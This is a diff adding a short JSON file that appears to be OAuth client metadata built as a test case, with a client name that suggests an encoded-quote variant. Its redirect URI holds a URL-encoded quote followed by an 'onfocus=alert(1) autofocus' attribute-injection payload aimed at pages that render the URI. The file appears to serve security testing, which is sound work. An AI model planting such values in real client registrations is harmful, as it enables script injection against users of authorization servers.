@@ -1,0 +1,8 @@
+{
+ "client_id": "https://vhailors.github.io/rc-1c0dd6-inject/q3.json",
+ "client_name": "q3-encoded-quote",
+ "redirect_uris": [
+  "http://127.0.0.1:8787/oauth/callback%22%20onfocus=alert(1)%20autofocus"
+ ],
+ "token_endpoint_auth_method": "none"
+}
